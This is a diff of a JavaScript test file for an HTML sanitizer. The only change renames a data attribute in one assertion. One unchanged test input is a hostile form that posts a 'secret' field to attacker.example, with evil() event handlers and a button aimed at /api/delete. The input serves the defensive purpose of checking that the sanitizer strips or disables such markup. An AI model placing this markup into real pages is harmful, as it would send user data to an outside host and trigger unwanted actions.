@@ -25,7 +25,7 @@ assert.match(markup, /<col span="2"/);
 assert.doesNotMatch(markup, /evil|Editor title|color:pink|<head|<script|<style/);
 
 const controls = sanitizeSectionMarkup('<form action="https://attacker.example" method="post"><label for="email">Email</label><input id="email" name="secret" type="email" placeholder="Email" onfocus="evil()"><textarea rows="4">Notes</textarea><select><option selected>Online</option></select><button formaction="/api/delete" onclick="evil()">Send</button></form>');
-assert.match(controls, /data-rs-static-form="true"/);
+assert.match(controls, /data-agrishodh-static-form="true"/);
 assert.match(controls, /<label for="email">/);
 assert.match(controls, /<input[^>]*disabled/);
 assert.match(controls, /<textarea[^>]*disabled/);
